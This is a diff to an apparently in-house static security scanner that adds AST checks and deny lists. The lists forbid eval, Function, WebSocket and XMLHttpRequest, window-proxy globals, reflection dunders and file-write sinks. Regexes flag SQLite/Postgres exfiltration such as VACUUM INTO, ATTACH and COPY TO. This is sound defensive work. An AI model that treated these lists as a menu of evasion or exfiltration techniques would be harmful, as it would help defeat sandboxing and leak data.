@@ -1092,6 +1092,25 @@ def scan_run_evals_gates(source_text: str, filename: str = "evals/run_evals.py")
                             findings.append(
                                 f"{filename}:L{node.lineno}: unallowlisted subprocess.run kwarg {kw.arg!r} in run_evals.py"
                             )
+    # Audit `items` inside `run_command_list`: strictly 1 binding (param) and 1 Load (`for label, cmd in items:`)!
+    if rcl_fn is not None:
+        if _count_name_bindings(rcl_fn, "items") != 1:
+            findings.append(f"{filename}: run_command_list() must never rebind or shadow `items`")
+        for_items_loops = [
+            n for n in ast.walk(rcl_fn)
+            if isinstance(n, ast.For)
+            and isinstance(n.iter, ast.Name)
+            and n.iter.id == "items"
+        ]
+        items_loads = [
+            n for n in ast.walk(rcl_fn)
+            if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == "items"
+        ]
+        if len(for_items_loops) != 1 or len(items_loads) != 1 or items_loads[0] is not for_items_loops[0].iter:
+            findings.append(
+                f"{filename}: run_command_list() must load `items` ONLY ONCE in `for label, cmd in items:` (mutation refused)"
+            )
+    _check_no_os_environ_mutation(tree, filename, findings)
     return findings
 
 
@@ -1335,9 +1354,52 @@ def scan_index_html(text: str, source: str = "web/index.html", *, strict_index: 
 
 _CSS_URL_RE = re.compile(r"url\(\s*(?:'([^']*)'|\"([^\"]*)\"|([^)]*))\s*\)", re.I)
 _CSS_IMPORT_RE = re.compile(r"@import\s+(?:url\(\s*)?(?:'([^']*)'|\"([^\"]*)\"|([^\s;)]+))", re.I)
-_CSS_IMAGE_SET_RE = re.compile(r"(?:-webkit-)?image-set\(\s*([^)]*)\)", re.I)
+_CSS_IMAGE_SET_HEAD_RE = re.compile(r"(?:-webkit-)?image-set\s*\(", re.I)
 _CSS_QUOTED_STR_RE = re.compile(r"'([^']*)'|\"([^\"]*)\"")
 _CSS_HEX_ESCAPE_RE = re.compile(r"\\([0-9a-fA-F]{1,6})[ \t\r\n\f]?")
+_CSS_STR_OR_COMMENT_RE = re.compile(r'"(?:\\.|[^"\\])*"|\'(?:\\.|[^\'\\])*\'|/\*[\s\S]*?\*/')
+
+
+def _strip_css_comments_preserving_strings(text: str) -> str:
+    """Strip CSS /* ... */ comments WITHOUT letting `/*` inside quoted strings swallow later rules."""
+    return _CSS_STR_OR_COMMENT_RE.sub(
+        lambda m: "" if m.group(0).startswith("/*") else m.group(0),
+        text,
+    )
+
+
+def _iter_css_image_set_args(text: str) -> list[str]:
+    """Extract balanced-paren argument bodies of all `image-set(...)` / `-webkit-image-set(...)` calls."""
+    bodies: list[str] = []
+    pos = 0
+    n = len(text)
+    while pos < n:
+        m = _CSS_IMAGE_SET_HEAD_RE.search(text, pos)
+        if not m:
+            break
+        start = m.end()
+        depth = 1
+        i = start
+        quote: str | None = None
+        while i < n and depth > 0:
+            ch = text[i]
+            if quote is not None:
+                if ch == "\\" and i + 1 < n:
+                    i += 2
+                    continue
+                if ch == quote:
+                    quote = None
+            else:
+                if ch in ("'", '"'):
+                    quote = ch
+                elif ch == "(":
+                    depth += 1
+                elif ch == ")":
+                    depth -= 1
+            i += 1
+        bodies.append(text[start : i - 1 if depth == 0 else i])
+        pos = i
+    return bodies
 
 
 def _decode_css_escapes(text: str) -> str:
@@ -1357,8 +1419,8 @@ def _decode_css_escapes(text: str) -> str:
 
 def scan_web_css(text: str, source: str = "web/src/tokens.css") -> list[str]:
     findings: list[str] = []
-    # Strip CSS comments first so prose comments don't cause false positives.
-    cleaned = re.sub(r"/\*.*?\*/", "", text, flags=re.S)
+    # Strip CSS comments string-aware so `content: "/*"` can never swallow subsequent url(...) rules!
+    cleaned = _strip_css_comments_preserving_strings(text)
     decoded = _decode_css_escapes(cleaned)
     seen: set[str] = set()
     for variant in (cleaned, decoded):
@@ -1376,8 +1438,7 @@ def scan_web_css(text: str, source: str = "web/src/tokens.css") -> list[str]:
                 if msg not in seen:
                     seen.add(msg)
                     findings.append(msg)
-        for m in _CSS_IMAGE_SET_RE.finditer(variant):
-            args_body = m.group(1)
+        for args_body in _iter_css_image_set_args(variant):
             for qm in _CSS_QUOTED_STR_RE.finditer(args_body):
                 val = (qm.group(1) if qm.group(1) is not None else qm.group(2) or "").strip()
                 if _is_external_or_whatwg_host_url(val) or "\\" in val:
@@ -1447,6 +1508,21 @@ const FORBIDDEN_PROP_NAMES = new Set([
   'dangerouslySetInnerHTML',
   'fromCharCode',
   'fromCodePoint',
+  'eval',
+  'Function',
+  'WebSocket',
+  'XMLHttpRequest',
+  'EventSource',
+  'Worker',
+  'SharedWorker',
+  'Image',
+  'Audio',
+  'Reflect',
+  'atob',
+  'cloneElement',
+]);
+const FORBIDDEN_CLONE_PROPS = new Set([
+  'href', 'src', 'action', 'formAction', 'style', 'dangerouslySetInnerHTML',
 ]);
 const FORBIDDEN_CSS_URL_STYLE_KEYS = new Set([
   'backgroundImage',
@@ -1468,6 +1544,16 @@ const GLOBAL_NET_HOSTS = new Set([
   'navigator',
   'document',
   'location',
+  'top',
+  'parent',
+  'frames',
+  'opener',
+]);
+const FORBIDDEN_WINDOW_PROXY_HOSTS = new Set([
+  'top',
+  'parent',
+  'frames',
+  'opener',
 ]);
 const FORBIDDEN_CREATE_ELEMENT_TAGS = new Set([
   'script', 'iframe', 'link', 'img', 'audio', 'video',
@@ -1562,14 +1648,53 @@ function scanBatch(files) {
 
     const constInits = new Map();
     const constCounts = new Map();
+    const createElementAliases = new Set(['createElement']);
+    const cloneElementAliases = new Set(['cloneElement']);
+    const reactNamespaceAliases = new Set(['React']);
+    const useConsoleReadHooks = new Set(['useConsoleRead']);
     const consoleReadAliases = new Set(['read', 'consoleRead']);
+
+    // Pass 0: collect import aliases (`import { createElement as h }`, `import * as R from 'react'`, `import { useConsoleRead as useRead }`)
+    function collectImportAliases(node) {
+      if (ts.isImportDeclaration(node) && node.importClause) {
+        const ic = node.importClause;
+        const spec = node.moduleSpecifier && ts.isStringLiteral(node.moduleSpecifier)
+          ? node.moduleSpecifier.text : '';
+        if (spec === 'react') {
+          if (ic.name && ts.isIdentifier(ic.name)) {
+            reactNamespaceAliases.add(ic.name.text);
+          }
+          if (ic.namedBindings) {
+            if (ts.isNamespaceImport(ic.namedBindings)) {
+              reactNamespaceAliases.add(ic.namedBindings.name.text);
+            } else if (ts.isNamedImports(ic.namedBindings)) {
+              for (const el of ic.namedBindings.elements) {
+                const orig = el.propertyName ? el.propertyName.text : el.name.text;
+                const local = el.name.text;
+                if (orig === 'createElement') createElementAliases.add(local);
+                if (orig === 'cloneElement') cloneElementAliases.add(local);
+              }
+            }
+          }
+        } else if (ic.namedBindings && ts.isNamedImports(ic.namedBindings)) {
+          for (const el of ic.namedBindings.elements) {
+            const orig = el.propertyName ? el.propertyName.text : el.name.text;
+            const local = el.name.text;
+            if (orig === 'useConsoleRead') useConsoleReadHooks.add(local);
+          }
+        }
+      }
+      ts.forEachChild(node, collectImportAliases);
+    }
+    collectImportAliases(sf);
+
     function isUseConsoleReadCall(expr) {
       const u = unwrapTsExpr(expr);
       return (
         u &&
         ts.isCallExpression(u) &&
         ts.isIdentifier(u.expression) &&
-        u.expression.text === 'useConsoleRead'
+        useConsoleReadHooks.has(u.expression.text)
       );
     }
     function collectConsts(node) {
@@ -1963,7 +2088,26 @@ function scanBatch(files) {
           if (fn === 'require' || fn === 'eval' || fn === 'Function' || fn === 'open') {
             report(node, `forbidden dynamic/navigation call ${fn}()`);
           }
-          if (fn === 'createElement') {
+          if (cloneElementAliases.has(fn)) {
+            if (node.arguments.length >= 2) {
+              const propsArg = unwrapTsExpr(node.arguments[1]);
+              if (!ts.isObjectLiteralExpression(propsArg)) {
+                report(node, `forbidden dynamic props in ${fn}()`);
+              } else {
+                for (const pr of propsArg.properties) {
+                  if (ts.isSpreadAssignment(pr)) {
+                    report(pr, `forbidden spread prop in ${fn}()`);
+                  } else if (ts.isPropertyAssignment(pr) || ts.isShorthandPropertyAssignment(pr)) {
+                    const kn = (ts.isIdentifier(pr.name) || ts.isStringLiteral(pr.name)) ? pr.name.text : null;
+                    if (kn === null || FORBIDDEN_CLONE_PROPS.has(kn)) {
+                      report(pr, `forbidden ${fn}() prop ${JSON.stringify(kn)}`);
+                    }
+                  }
+                }
+              }
+            }
+          }
+          if (createElementAliases.has(fn)) {
             if (node.arguments.length === 0) {
               report(node, 'createElement() with no tag');
             } else {
@@ -2044,7 +2188,7 @@ function scanBatch(files) {
           if (
             prop === 'createElement' &&
             ts.isIdentifier(node.expression.expression) &&
-            (node.expression.expression.text === 'document' || node.expression.expression.text === 'React')
+            (node.expression.expression.text === 'document' || reactNamespaceAliases.has(node.expression.expression.text))
           ) {
             if (node.arguments.length === 0) {
               report(node, `${node.expression.expression.text}.createElement() with no tag`);
@@ -2129,6 +2273,13 @@ function scanBatch(files) {
             report(node, 'forbidden non-call reference/aliasing of fetch');
           }
         }
+        if (node.text === 'eval' || node.text === 'Function') {
+          const p = node.parent;
+          const isPropName = p && (ts.isPropertyAssignment(p) || ts.isPropertyAccessExpression(p) || ts.isPropertySignature(p) || ts.isTypeReferenceNode(p)) && (p.name === node || p.typeName === node);
+          if (!isPropName) {
+            report(node, `forbidden reference/aliasing of ${node.text}`);
+          }
+        }
         if (node.text === 'open') {
           const p = node.parent;
           const isDirectCall = p && ts.isCallExpression(p) && p.expression === node;
@@ -2137,7 +2288,7 @@ function scanBatch(files) {
             report(node, 'forbidden non-call reference/aliasing of open');
           }
         }
-        // Forbid aliasing or destructuring global hosts (`window`, `globalThis`, `self`, `navigator`, `document`, `location`)
+        // Forbid aliasing or destructuring global hosts (`window`, `globalThis`, `self`, `navigator`, `document`, `location`, `top`, `parent`, `frames`, `opener`)
         if (GLOBAL_NET_HOSTS.has(node.text)) {
           const p = node.parent;
           const isPropAccessBase = p && ts.isPropertyAccessExpression(p) && p.expression === node;
@@ -2151,6 +2302,11 @@ function scanBatch(files) {
             ts.isParameter(p) ||
             ts.isVariableDeclaration(p) && p.name === node
           ) && (p.name === node || p.typeName === node);
+          // Exact single audited local `const parent = last.trail[kept].el` in ReportPage.tsx
+          const isAuditedLocalParent =
+            rel === 'web/src/ReportPage.tsx' &&
+            node.text === 'parent' &&
+            constCounts.get('parent') === 1;
           // Exact single audited fallback in ReportPage.tsx: `const doc = target?.ownerDocument ?? document`
           const isAuditedOwnerDocFallback =
             rel === 'web/src/ReportPage.tsx' &&
@@ -2161,7 +2317,11 @@ function scanBatch(files) {
             p.right === node &&
             ts.isPropertyAccessExpression(p.left) &&
             p.left.name.text === 'ownerDocument';
-          if (!isPropAccessBase && !isPropName && !isAuditedOwnerDocFallback) {
+          if (FORBIDDEN_WINDOW_PROXY_HOSTS.has(node.text)) {
+            if (!isPropName && !isAuditedLocalParent) {
+              report(node, `forbidden window-proxy global reference ${node.text}`);
+            }
+          } else if (!isPropAccessBase && !isPropName && !isAuditedOwnerDocFallback) {
             report(node, `forbidden aliasing/destructuring/non-member reference to global ${node.text}`);
           }
         }
@@ -2463,6 +2623,8 @@ FORBIDDEN_REEXPORT_SYMBOLS: frozenset[str] = frozenset({
     "make_openai_compat_call", "make_anthropic_call", "build_call", "stream_call",
     "_fetch", "_OPENER", "anyio", "sqlite3", "ctypes", "importlib",
     "wire_transport", "tsa", "write_export", "logging",
+    "bltns", "_os", "_sys", "_io", "io", "_shutil", "_get_command_stdout",
+    "FileIO", "TestClient", "testclient",
 })
 ALLOWED_OWNING_REEXPORT_SOURCES: frozenset[tuple[str, str]] = frozenset({
     ("packages.spine.api", "oidc"),
@@ -2497,6 +2659,31 @@ ALLOWED_STARLETTE_IMPORTS: dict[str, frozenset[tuple[str, str]]] = {
         ("starlette.exceptions", "HTTPException"),
     }),
 }
+ALLOWED_FASTAPI_GENERAL_IMPORTS: frozenset[tuple[str, str]] = frozenset({
+    ("fastapi", "APIRouter"),
+    ("fastapi", "Cookie"),
+    ("fastapi", "Depends"),
+    ("fastapi", "FastAPI"),
+    ("fastapi", "HTTPException"),
+    ("fastapi", "Request"),
+    ("fastapi", "Response"),
+    ("fastapi.exception_handlers", "http_exception_handler"),
+    ("fastapi.exceptions", "RequestValidationError"),
+    ("fastapi.responses", "FileResponse"),
+    ("fastapi.responses", "HTMLResponse"),
+    ("fastapi.responses", "JSONResponse"),
+    ("fastapi.responses", "PlainTextResponse"),
+    ("fastapi.responses", "RedirectResponse"),
+})
+ALLOWED_FASTAPI_FILE_EXTRA_IMPORTS: dict[str, frozenset[tuple[str, str]]] = {
+    "packages/spine/api/app.py": frozenset({
+        ("fastapi.staticfiles", "StaticFiles"),
+    }),
+}
+ALLOWED_CLASS_DUNDER_SITES: frozenset[tuple[str, str]] = frozenset({
+    ("packages/spine/criteria/people.py", "exc.__class__"),
+    ("packages/spine/tenancy.py", "exc.__class__"),
+})
 ALLOWED_LOGGING_ATTRS: frozenset[str] = frozenset({
     "getLogger", "basicConfig", "INFO", "WARNING", "ERROR", "DEBUG", "CRITICAL",
     "Logger", "NullHandler",
@@ -2539,10 +2726,11 @@ FORBIDDEN_REFLECTION_DUNDERS: frozenset[str] = frozenset({
     "__builtins__", "__globals__", "__subclasses__", "__import__",
     "__bases__", "__loader__", "__spec__", "__code__", "__closure__",
     "__func__", "__getattribute__", "__delattr__",
-    "__traceback__", "__get__",
+    "__traceback__", "__get__", "mro",
     "f_builtins", "f_globals", "f_locals", "tb_frame",
     "_getframe", "currentframe", "stack", "getmembers", "getmembers_static", "getattr_static",
     "meta_path", "path_hooks", "path_importer_cache", "find_spec", "load_module",
+    "bltns", "_os", "_sys", "_io", "_shutil", "_get_command_stdout",
 })
 ALLOWED_EXEC_MODULE_SITES: frozenset[tuple[str, str]] = frozenset({
     ("evals/tranche/honesty.py", "spec.loader.exec_module"),
@@ -2674,8 +2862,9 @@ _SQL_COPY_TO_RE = re.compile(
     r"\bCOPY\b[\s\S]*?\bTO\b",
     re.I,
 )
+_SQL_COMMENT_RE = re.compile(r"/\*[\s\S]*?\*/|--[^\n]*")
 _SQL_SQLITE_EXFIL_RE = re.compile(
-    r"\bVACUUM\b[\s\S]*?\bINTO\b|\bATTACH\s+(?:DATABASE\s+)?",
+    r"\bVACUUM\b[\s\S]*?\bINTO\b|\bATTACH\b",
     re.I,
 )
 
@@ -2788,7 +2977,7 @@ def _resolve_str_values(
             elif isinstance(part, ast.FormattedValue) or (
                 _AST_INTERPOLATION is not None and isinstance(part, _AST_INTERPOLATION)
             ):
-                pvals, pdyn = _resolve_str_values(part.value, env, depth=depth + 1)
+                pvals, pdyn = _resolve_str_values(part.value, env, depth=depth + 1, seq_env=seq_env)
                 if pdyn or not pvals:
                     any_dyn = True
                     # Still preserve surrounding literal fragments for partial match checks
@@ -2800,18 +2989,18 @@ def _resolve_str_values(
         return acc, any_dyn
 
     if isinstance(node, ast.BinOp) and isinstance(node.op, ast.Add):
-        lvals, ldyn = _resolve_str_values(node.left, env, depth=depth + 1)
-        rvals, rdyn = _resolve_str_values(node.right, env, depth=depth + 1)
+        lvals, ldyn = _resolve_str_values(node.left, env, depth=depth + 1, seq_env=seq_env)
+        rvals, rdyn = _resolve_str_values(node.right, env, depth=depth + 1, seq_env=seq_env)
         if lvals and rvals:
             return {a + b for a in list(lvals)[:8] for b in list(rvals)[:8]}, (ldyn or rdyn)
         return lvals | rvals, True
 
     if isinstance(node, ast.BinOp) and isinstance(node.op, ast.Mod):
-        lvals, ldyn = _resolve_str_values(node.left, env, depth=depth + 1)
+        lvals, ldyn = _resolve_str_values(node.left, env, depth=depth + 1, seq_env=seq_env)
         if lvals and not ldyn:
             out_mod: set[str] = set()
             if isinstance(node.right, ast.Tuple):
-                elt_sets = [_resolve_str_values(e, env, depth=depth + 1) for e in node.right.elts]
+                elt_sets = [_resolve_str_values(e, env, depth=depth + 1, seq_env=seq_env) for e in node.right.elts]
                 if all(vs and not d for vs, d in elt_sets):
                     args_t = tuple(next(iter(vs)) for vs, _ in elt_sets)
                     for lv in lvals:
@@ -2828,8 +3017,8 @@ def _resolve_str_values(
                     if dk is None:
                         ok_map = False
                         break
-                    kvs, kd = _resolve_str_values(dk, env, depth=depth + 1)
-                    vvs, vd = _resolve_str_values(dv, env, depth=depth + 1)
+                    kvs, kd = _resolve_str_values(dk, env, depth=depth + 1, seq_env=seq_env)
+                    vvs, vd = _resolve_str_values(dv, env, depth=depth + 1, seq_env=seq_env)
                     if kd or vd or not kvs or not vvs:
                         ok_map = False
                         break
@@ -2843,7 +3032,7 @@ def _resolve_str_values(
                     if out_mod:
                         return out_mod, False
             else:
-                rvals, rdyn = _resolve_str_values(node.right, env, depth=depth + 1)
+                rvals, rdyn = _resolve_str_values(node.right, env, depth=depth + 1, seq_env=seq_env)
                 if rvals and not rdyn:
                     for lv in lvals:
                         for rv in rvals:
@@ -2920,7 +3109,7 @@ def _resolve_str_values(
             and fn.value.id in ("bytes", "bytearray")
             and len(node.args) == 1
         ):
-            avals, adyn = _resolve_str_values(node.args[0], env, depth=depth + 1)
+            avals, adyn = _resolve_str_values(node.args[0], env, depth=depth + 1, seq_env=seq_env)
             out: set[str] = set()
             for a in avals:
                 try:
@@ -2933,7 +3122,7 @@ def _resolve_str_values(
         if isinstance(fn, ast.Attribute) and fn.attr in (
             "b64decode", "urlsafe_b64decode", "b32decode", "b16decode",
         ) and len(node.args) >= 1:
-            avals, adyn = _resolve_str_values(node.args[0], env, depth=depth + 1)
+            avals, adyn = _resolve_str_values(node.args[0], env, depth=depth + 1, seq_env=seq_env)
             decoder = getattr(base64, fn.attr)
             out = set()
             for a in avals:
@@ -2951,8 +3140,8 @@ def _resolve_str_values(
             and fn.value.id == "codecs"
             and len(node.args) == 2
         ):
-            svals, sdyn = _resolve_str_values(node.args[0], env, depth=depth + 1)
-            evals, edyn = _resolve_str_values(node.args[1], env, depth=depth + 1)
+            svals, sdyn = _resolve_str_values(node.args[0], env, depth=depth + 1, seq_env=seq_env)
+            evals, edyn = _resolve_str_values(node.args[1], env, depth=depth + 1, seq_env=seq_env)
             out = set()
             for s in svals:
                 for enc in evals:
@@ -2969,14 +3158,14 @@ def _resolve_str_values(
         # expr.decode(...) / .encode(...) / .lower() / .upper() / .strip() / .replace(...) / .join(...)
         if isinstance(fn, ast.Attribute):
             if fn.attr in ("decode", "encode"):
-                return _resolve_str_values(fn.value, env, depth=depth + 1)
+                return _resolve_str_values(fn.value, env, depth=depth + 1, seq_env=seq_env)
             if fn.attr in ("lower", "upper", "strip", "lstrip", "rstrip"):
-                bvals, bdyn = _resolve_str_values(fn.value, env, depth=depth + 1)
+                bvals, bdyn = _resolve_str_values(fn.value, env, depth=depth + 1, seq_env=seq_env)
                 return {getattr(v, fn.attr)() for v in bvals}, bdyn
             if fn.attr == "replace" and len(node.args) == 2:
-                bvals, bdyn = _resolve_str_values(fn.value, env, depth=depth + 1)
-                ovals, odyn = _resolve_str_values(node.args[0], env, depth=depth + 1)
-                nvals, ndyn = _resolve_str_values(node.args[1], env, depth=depth + 1)
+                bvals, bdyn = _resolve_str_values(fn.value, env, depth=depth + 1, seq_env=seq_env)
+                ovals, odyn = _resolve_str_values(node.args[0], env, depth=depth + 1, seq_env=seq_env)
+                nvals, ndyn = _resolve_str_values(node.args[1], env, depth=depth + 1, seq_env=seq_env)
                 if bvals and ovals and nvals:
                     return (
                         {b.replace(o, n) for b in bvals for o in ovals for n in nvals},
@@ -2984,7 +3173,7 @@ def _resolve_str_values(
                     )
                 return set(), True
             if fn.attr == "join" and len(node.args) == 1:
-                sep_vals, sep_dyn = _resolve_str_values(fn.value, env, depth=depth + 1)
+                sep_vals, sep_dyn = _resolve_str_values(fn.value, env, depth=depth + 1, seq_env=seq_env)
                 arg = node.args[0]
                 if not sep_vals:
                     return set(), True
@@ -2995,7 +3184,7 @@ def _resolve_str_values(
                     and arg.func.id == "reversed"
                     and len(arg.args) == 1
                 ):
-                    rvals, rdyn = _resolve_str_values(arg.args[0], env, depth=depth + 1)
+                    rvals, rdyn = _resolve_str_values(arg.args[0], env, depth=depth + 1, seq_env=seq_env)
                     return {s.join(reversed(r)) for s in sep_vals for r in rvals}, (sep_dyn or rdyn or not rvals)
                 # "".join(chr(c) for c in (115, 116, 111, 114, 101)) / [chr(c) for c in [...]]
                 if isinstance(arg, (ast.GeneratorExp, ast.ListComp)) and len(arg.generators) == 1:
@@ -3019,7 +3208,7 @@ def _resolve_str_values(
                     parts_sets: list[set[str]] = []
                     any_dyn = sep_dyn
                     for elt in arg.elts:
-                        ev, ed = _resolve_str_values(elt, env, depth=depth + 1)
+                        ev, ed = _resolve_str_values(elt, env, depth=depth + 1, seq_env=seq_env)
                         if ed or not ev:
                             any_dyn = True
                             return set(), True
@@ -3038,10 +3227,10 @@ def _resolve_str_values(
                     return joined_vals, any_dyn
                 return set(), True
             if fn.attr == "format":
-                bvals, bdyn = _resolve_str_values(fn.value, env, depth=depth + 1)
-                pos_vals = [_resolve_str_values(a, env, depth=depth + 1) for a in node.args]
+                bvals, bdyn = _resolve_str_values(fn.value, env, depth=depth + 1, seq_env=seq_env)
+                pos_vals = [_resolve_str_values(a, env, depth=depth + 1, seq_env=seq_env) for a in node.args]
                 kw_vals = {
-                    kw.arg: _resolve_str_values(kw.value, env, depth=depth + 1)
+                    kw.arg: _resolve_str_values(kw.value, env, depth=depth + 1, seq_env=seq_env)
                     for kw in node.keywords
                     if kw.arg
                 }
@@ -3074,7 +3263,7 @@ def _resolve_seq_of_strings(
     if isinstance(node, (ast.List, ast.Tuple, ast.Set)):
         items: list[set[str]] = []
         for elt in node.elts:
-            vals, _ = _resolve_str_values(elt, env)
+            vals, _ = _resolve_str_values(elt, env, seq_env=seq_env)
             items.append(vals)
         return items
     return None
@@ -3135,17 +3324,25 @@ def _build_scope_envs(
                     _bind_target(te, ve)
 
     def _iter_scope_nodes(nodes: list[ast.stmt]):
-        """Yield AST nodes belonging to this scope without descending into nested function bodies."""
-        stack_n: list[ast.AST] = list(nodes)
-        while stack_n:
-            cur = stack_n.pop()
+        """Yield AST nodes belonging to this scope in forward order without descending into nested defs."""
+        for cur in nodes:
             yield cur
             if isinstance(cur, (ast.FunctionDef, ast.AsyncFunctionDef)):
                 continue
-            stack_n.extend(ast.iter_child_nodes(cur))
+            for child in ast.iter_child_nodes(cur):
+                if isinstance(child, (ast.FunctionDef, ast.AsyncFunctionDef)):
+                    continue
+                if isinstance(child, ast.stmt):
+                    yield from _iter_scope_nodes([child])
+                else:
+                    yield child
+                    for sub in ast.walk(child):
+                        if sub is not child and not isinstance(sub, (ast.FunctionDef, ast.AsyncFunctionDef)):
+                            yield sub
 
-    # Seed from imports, assignments, tuple unpacks, and for-loops (2 passes so chained defs settle).
+    # Seed from imports, assignments, tuple unpacks, AugAssign(+=), and for-loops (2 passes).
     scope_nodes = list(_iter_scope_nodes(body))
+    applied_aug_ids: set[int] = set()
     for _pass in range(2):
         for node in scope_nodes:
             if isinstance(node, ast.Import):
@@ -3166,6 +3363,18 @@ def _build_scope_envs(
                 _record_binding(node.target.id, node.value)
             elif isinstance(node, ast.NamedExpr) and isinstance(node.target, ast.Name):
                 _record_binding(node.target.id, node.value)
+            elif (
+                isinstance(node, ast.AugAssign)
+                and isinstance(node.op, ast.Add)
+                and isinstance(node.target, ast.Name)
+                and id(node) not in applied_aug_ids
+            ):
+                base_vals = str_env.get(node.target.id)
+                add_vals, _ = _resolve_str_values(node.value, str_env, seq_env=seq_env)
+                if base_vals and add_vals:
+                    applied_aug_ids.add(id(node))
+                    combined = {a + b for a in list(base_vals)[:8] for b in list(add_vals)[:8]}
+                    str_env[node.target.id] = set(base_vals) | combined
             elif isinstance(node, ast.For):
                 if isinstance(node.target, ast.Name):
                     seq = _resolve_seq_of_strings(node.iter, str_env, seq_env)
@@ -3321,7 +3530,7 @@ def _classify_file_write_call(
             base = alias_env.get(fn.value.id, fn.value.id)
             resolved = f"{base}.{fn.attr}"
             # If base is NOT a class/module (e.g., `path.open(...)`), it's a bound method
-            if base not in ("pathlib.Path", "Path", "PosixPath", "WindowsPath", "os", "posix", "io", "codecs", "shutil", "tempfile", "json", "csv", "packages.spine.proof.export"):
+            if base not in ("pathlib.Path", "Path", "PosixPath", "WindowsPath", "os", "posix", "io", "codecs", "shutil", "tempfile", "json", "csv", "dataclasses", "packages.spine.proof.export"):
                 is_bound_method = True
         elif (
             isinstance(fn.value, ast.Call)
@@ -3343,12 +3552,20 @@ def _classify_file_write_call(
             if isinstance(cur, ast.Name):
                 parts.append(alias_env.get(cur.id, cur.id))
                 resolved = ".".join(reversed(parts))
+            else:
+                resolved = f"<expr>.{fn.attr}"
+                is_bound_method = True
+        else:
+            # P0-3: Any expression receiver (`[Path(...)][0].write_text(...)`, `(a if c else b).open('w')`,
+            # `(p := Path(...)).write_bytes(...)`) is treated as a bound method!
+            resolved = f"<expr>.{fn.attr}"
+            is_bound_method = True
 
     if not resolved:
         return False, None, ""
 
-    # 1. open(...) / io.open(...) / codecs.open(...) (direct or aliased `w = open`)
-    if resolved in ("open", "builtins.open", "io.open", "codecs.open"):
+    # 1. open(...) / io.open(...) / codecs.open(...) / io.FileIO(...) (direct or aliased `w = open`)
+    if resolved in ("open", "builtins.open", "io.open", "codecs.open", "io.FileIO", "_io.FileIO", "FileIO"):
         path_arg = call.args[0] if (call.args and not isinstance(call.args[0], ast.Starred)) else next(
             (kw.value for kw in call.keywords if kw.arg == "file"), None
         )
@@ -3413,7 +3630,8 @@ def _classify_file_write_call(
         )
         return True, path_arg, resolved
     if (
-        resolved.endswith((".rename", ".hardlink_to", ".symlink_to", ".touch"))
+        resolved.endswith((".rename", ".hardlink_to", ".symlink_to", ".touch", ".move"))
+        or (resolved.endswith(".copy") and is_bound_method and (call.args or call.keywords))
         or resolved in (
             "Path.replace", "pathlib.Path.replace", "PosixPath.replace", "WindowsPath.replace",
             "Path.rename", "pathlib.Path.rename", "Path.copy", "pathlib.Path.copy",
@@ -3422,8 +3640,7 @@ def _classify_file_write_call(
         or (
             resolved.endswith(".replace")
             and is_bound_method
-            and len(call.args) == 1
-            and not call.keywords
+            and (len(call.args) == 1 or _has_star_args_or_kwargs(call))
         )
     ):
         path_arg = (
@@ -3484,11 +3701,18 @@ def _classify_file_write_call(
         if has_dir or not delete_ok:
             return True, None, "NamedTemporaryFile(non-ephemeral)"
         return False, None, ""
-    if resolved in ("tempfile.mkstemp", "mkstemp"):
+    if resolved in ("tempfile.mkstemp", "mkstemp", "tempfile.mkdtemp", "mkdtemp"):
         return True, None, resolved
+    if resolved in (
+        "tempfile.TemporaryFile", "TemporaryFile",
+        "tempfile.SpooledTemporaryFile", "SpooledTemporaryFile",
+    ):
+        if _has_star_args_or_kwargs(call) or any(kw.arg == "dir" for kw in call.keywords):
+            return True, None, f"{resolved}(non-ephemeral)"
+        return False, None, ""
 
     # 7. Additional persistence sinks: sqlite3.connect / sqlite3.Connection,
-    #    logging.*FileHandler, shutil.copy*/move/make_archive, os.rename/replace/link/symlink/mknod
+    #    logging.*FileHandler, shutil.copy*/move/make_archive/unpack_archive, os.rename/replace/link/symlink/mknod
     if resolved in ("sqlite3.connect", "sqlite3.Connection"):
         db_arg = call.args[0] if (call.args and not isinstance(call.args[0], ast.Starred)) else next(
             (kw.value for kw in call.keywords if kw.arg == "database"), None
@@ -3505,6 +3729,7 @@ def _classify_file_write_call(
         "logging.handlers.TimedRotatingFileHandler", "logging.handlers.WatchedFileHandler",
         "shutil.copy", "shutil.copy2", "shutil.copyfile", "shutil.copytree",
         "shutil.move", "shutil.make_archive", "shutil.copyfileobj",
+        "shutil._make_tarball", "shutil._make_zipfile", "shutil.unpack_archive",
         "os.rename", "os.replace", "os.link", "os.symlink", "os.mknod",
         "posix.rename", "posix.replace", "posix.link", "posix.symlink",
     ):
@@ -3584,8 +3809,8 @@ def _is_audited_ephemeral_tempdir_write(
         return False
     target_var = path_arg.id
 
-    # Require `tempfile` to never be shadowed inside `func_node` (P0-3 B3.7)!
-    if _count_name_bindings(func_node, "tempfile") != 0:
+    # Require `tempfile` and `os` to never be shadowed inside `func_node` (P0-3 B3.7 & R2-prepush)!
+    if _count_name_bindings(func_node, "tempfile") != 0 or _count_name_bindings(func_node, "os") != 0:
         return False
 
     # Walk parent `ast.With` blocks inside func_node that contain `write_call`.
@@ -3770,7 +3995,7 @@ def scan_python_source(
         elif isinstance(node, ast.Attribute):
             if (
                 isinstance(node.value, ast.Name)
-                and node.value.id in ("subprocess", "os", "posix", "sys")
+                and node.value.id in ("subprocess", "os", "posix", "sys", "logging", "inspect", "sqlite3")
             ):
                 allowed_sys_os_sub_load_ids.add(id(node.value))
         elif isinstance(node, ast.Subscript) and isinstance(node.ctx, ast.Load) and _is_providers_ref(node.value):
@@ -3843,6 +4068,10 @@ def scan_python_source(
                 if top == "starlette":
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: forbidden whole-module starlette import {mod!r}"
+                    )
+                if top == "fastapi":
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: forbidden whole-module fastapi import {mod!r}"
                     )
                 if top == "sqlite3":
                     if rel_posix not in ALLOWED_SQLITE3_IMPORTERS or mod != "sqlite3" or alias.asname is not None:
@@ -3962,6 +4191,13 @@ def scan_python_source(
                         findings.append(
                             f"{rel_posix}:L{node.lineno}: unallowlisted starlette import `from {mod} import {a.name}`"
                         )
+            if top == "fastapi":
+                allowed_fa = ALLOWED_FASTAPI_GENERAL_IMPORTS | ALLOWED_FASTAPI_FILE_EXTRA_IMPORTS.get(rel_posix, frozenset())
+                for a in node.names:
+                    if a.asname is not None or (mod, a.name) not in allowed_fa:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted fastapi import `from {mod} import {a.name}`"
+                        )
             if top == "sqlite3":
                 findings.append(
